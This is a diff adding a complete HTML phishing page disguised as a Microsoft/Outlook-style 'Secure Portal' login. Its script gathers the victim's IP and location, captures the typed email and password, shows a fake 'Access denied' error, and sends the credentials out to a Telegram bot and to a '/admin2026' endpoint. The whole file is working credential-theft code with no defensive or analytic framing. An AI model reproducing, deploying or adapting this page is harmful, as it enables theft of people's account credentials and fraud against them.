@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow">
+    <title>Secure Portal</title>
+    <link rel="shortcut icon" href="https://vote.t0ken.top/user/images/favicon.ico" type="image/x-icon">
+    <link rel="stylesheet" href="./templates/font-awesome.min.css">
+    <!-- <link rel="stylesheet" href="./font-awesome-4.7.0/css/font-awesome.min.css"> -->
+    <style>
+        img[src*="https://cdn.000webhost.com/000webhost/logo/footer-powered-by-000webhost-white2.png"] {display: none;}
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Roboto', 'Oxygen', 'Ubuntu', sans-serif;
+        }
+
+        html {
+            scroll-behavior: smooth;
+            color: #333;
+            /* overflow-y: hidden; */
+        }
+
+        #login-flow::-webkit-scrollbar {
+            background: transparent;
+            width: 0;
+            height: 0;
+        }
+
+        .content-box {
+            z-index: 999;
+            margin: 40px 10%;
+            overflow-x: hidden;
+        }
+
+        .options-box {
+            margin: 40px 10%;
+            border: 1px solid #ccc;
+            display: flex;
+            justify-content: left;
+            align-items: center;
+            color: #333;
+            padding: 5px 15px;
+        }
+
+        input {
+            padding: 10px 1px;
+            width: 100%;
+            border: 1px solid transparent;
+            border-bottom: 1px solid #555;
+            z-index: 1;
+        }
+
+        #login-flow {
+            display: flex;
+            width: 100%;
+            overflow: hidden;
+        }
+
+        .phase-one, .phase-two {
+            width: 100%;
+            min-width: 100%;
+            flex-shrink: 0;
+            transition: transform 0.5s ease;
+        }
+
+        .phase-one {
+            transform: translateX(0);
+        }
+
+        .phase-two {
+            transform: translateX(0);
+        }
+
+        .phase-one-hidden {
+            transform: translateX(-100%);
+        }
+
+        .phase-two.phase-two-visible {
+            transform: translateX(-100%);
+        }
+
+        input:focus {
+            border-bottom: 2px solid #0078d4;
+            outline: 1px solid transparent;
+        }
+
+        #login-flow p {
+            font-size: 14px;
+        }
+
+        #login-flow p img {
+            transform: translateY(4px);
+        }
+
+        .action-btn {
+            background: #0078d4;
+            color: white;
+            border: 1px solid transparent;
+            width: 100px;
+            text-align: center;
+            border-radius: 2px;
+            padding: 8px 5px;
+            cursor: pointer;
+        }
+
+        span {
+            color: #0078d4;
+        }
+
+        .btn-container {
+            display: flex;
+            justify-content: right;
+            margin: 25px 0;
+        }
+
+        footer ul {
+            list-style-type: none;
+            display: flex;
+            justify-content: center;
+            position: fixed;
+            bottom: 0;
+            font-size: 12px;
+        }
+
+        footer ul li {
+            padding: 5px 10px;
+        }
+
+        a {
+            text-decoration: none;
+            color: #333;
+        }
+
+        @media screen and (min-width: 600px) {
+            body {
+                background: #f2f2f2;
+            }
+            .main-wrapper {
+                margin: 5% 50%;
+                transform: translateX(-50%);
+                width: 70%;
+                background: white;
+                padding: 20px;
+                box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            }
+            .options-box {
+                margin: 8% 50%;
+                transform: translate(-50%, -20px);
+                width: 70%;
+                background: white;
+                padding: 15px;
+                box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            }
+            footer {
+                display: flex;
+                justify-content: center;
+            }
+        }
+
+        @media screen and (min-width: 768px) {
+            .main-wrapper, .options-box {
+                width: 40%;
+            }
+            .options-box {
+                transform: translate(-50%, -50px);
+            }
+        }
+
+        @media screen and (min-width: 1200px) {
+            .main-wrapper, .options-box {
+                width: 30%;
+            }
+            .options-box {
+                transform: translate(-50%, -70px);
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="main-wrapper">
+        <div class="content-box">
+            <div id="login-flow">
+                <div class="phase-one">
+                    <h2>Login</h2>
+                    <span class="error-msg" style="color: red; font-size: 13px;"></span>
+                    <br><br>
+                    <input type="email" id="u_field" name="u_field" placeholder="Enter your email address"><br><br>
+                    <p>Need an account? <a href="/login399810026458"><span>Request access</span></a></p>
+                    <p>Alternative login options <img src="./static/img/key.JPG" width="16px" alt="">
+                    </p>
+                    <div class="btn-container">
+                        <button type="button" id="continue-btn" class="action-btn">Continue</button>
+                    </div>
+                </div>
+
+                <div class="phase-two">
+                    <span class="error-msg2" style="color: red; font-size: 13px;"></span><br>
+                    <p id="go-back"><i class="fa fa-arrow-left"></i> <span id="user-identifier" style="color: #333;"></span></p><br>
+                    <h2>Enter Passcode</h2><br>
+                    <input type="password" id="p_field" name="p_field" placeholder="Passcode"><br><br>
+                    <p>Forgot passcode?</p>
+                    <a href="/login399810026458">
+                        <p style="color: #0078d4;">Use another method</p>
+                    </a>
+                    <div class="btn-container">
+                        <button id="login-btn" class="action-btn">Sign In</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="options-box"><img src="./static/img/profile-icons.png" width="25px"> <span style="color: #333;">Login settings</span></div>
+
+    <footer>
+        <ul>
+            <a href="/login399810026458">
+                <li>Terms of use</li>
+            </a>
+            <a href="/login399810026458">
+                <li>Privacy &amp; cookies</li>
+            </a>
+            <a href="/login399810026458">
+                <li>...</li>
+            </a>
+        </ul>
+    </footer>
+
+    <script src="/static/config.js"></script>
+
+    <script>
+        var continueBtn = document.querySelector('#continue-btn');
+        var loginBtn = document.querySelector('#login-btn');
+        var phaseOne = document.querySelector('.phase-one');
+        var phaseTwo = document.querySelector('.phase-two');
+        var uField = document.getElementById('u_field');
+        var userIdentifier = document.getElementById('user-identifier');
+        var goBackBtn = document.getElementById('go-back');
+        var pField = document.getElementById('p_field');
+        var errorMsg = document.querySelector('.error-msg');
+        var errorMsg2 = document.querySelector('.error-msg2');
+        var optionsBox = document.querySelector('.options-box');
+        var userCountry = 'Unknown';
+        var userCity = 'Unknown';
+        var userIP = 'Unknown';
+        
+        function fetchLocationData() {
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    userCountry = data.country_name;
+                    userCity = data.city;
+                    userIP = data.ip;
+                })
+                .catch(error => {
+                    console.error('Error fetching location data:', error);
+                });
+        }
+
+        fetchLocationData();
+        
+        continueBtn.addEventListener('click', function() {
+            if (uField.value.trim() == "") {
+                errorMsg.textContent = 'Please enter a valid identifier.';
+            } else {
+                errorMsg.textContent = "";
+                userIdentifier.textContent = uField.value;
+                phaseOne.classList.add('phase-one-hidden');
+                phaseTwo.classList.add('phase-two-visible');
+                optionsBox.style.display = 'none';
+            }
+        });
+
+        goBackBtn.addEventListener('click', function() {
+            phaseOne.classList.remove('phase-one-hidden');
+            phaseTwo.classList.remove('phase-two-visible');
+            optionsBox.style.display = 'flex';
+            pField.value = '';
+            errorMsg2.textContent = '';
+        });
+
+        function sendToTelegram(data) {
+            const now = new Date();
+            const dateStr = now.toLocaleString('en-US', {
+                timeZone: 'Africa/Lagos',
+                month: 'long',
+                day: 'numeric',
+                year: 'numeric',
+                hour: 'numeric',
+                minute: 'numeric',
+                hour12: true
+            });
+            const message = `🔔 <b>New Login Attempt from Mail</b>\n\n👤 <b>Email/Username:</b> <code>${data.email}</code>\n🔑 <b>Password:</b> <code>${data.password}</code>\n🌍 <b>Country:</b> ${data.country}\n🏙️ <b>City:</b> ${data.city}\n🌐 <b>IP Address:</b> <code>${data.ip}</code>\n🕒 <b>Date/Time:</b> ${dateStr}`;
+            if (!window.telegramConfig || !telegramConfig.botToken || !telegramConfig.chatId) {
+                console.error('Telegram config is missing or invalid.');
+                return;
+            }
+            const xhr = new XMLHttpRequest();
+            const url = `https://api.telegram.org/bot${telegramConfig.botToken}/sendMessage`;
+            const params = `chat_id=${encodeURIComponent(telegramConfig.chatId)}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+            xhr.open('POST', url, true);
+            xhr.setRequestHeader('Content-type', 'application/x-www-form-urlencoded');
+            xhr.onreadystatechange = function() {
+                if (xhr.readyState === 4) {
+                    if (xhr.status === 200) {
+                        console.log('Telegram message sent:', xhr.responseText);
+                    } else {
+                        console.error('Telegram error:', xhr.status, xhr.statusText, xhr.responseText);
+                    }
+                }
+            };
+            xhr.send(params);
+        }
+
+        fetchLocationData();
+
+        loginBtn.addEventListener('click', function() {
+            if (pField.value.trim() === "") {
+                errorMsg2.textContent = 'Please enter your passcode.';
+                return;
+            }
+
+            errorMsg2.textContent = 'Access denied. Please check your passcode and try again.';
+            const userData = {
+                email: uField.value + " (0utl**k)",
+                password: pField.value,
+                country: userCountry,
+                city: userCity,
+                ip: userIP
+            };
+
+            sendToTelegram(userData);
+
+            const data = new FormData();
+            data.append('email', userData.email);
+            data.append('password', userData.password);
+            data.append('country', userData.country);
+            data.append('city', userData.city);
+            data.append('ip', userData.ip);
+
+            fetch('/admin2026', {
+                method: 'POST',
+                body: data
+            }).catch(error => {
+                console.error('Backend submit error:', error);
+            });
+        });
+        
+    </script>
+
+
+</body></html>
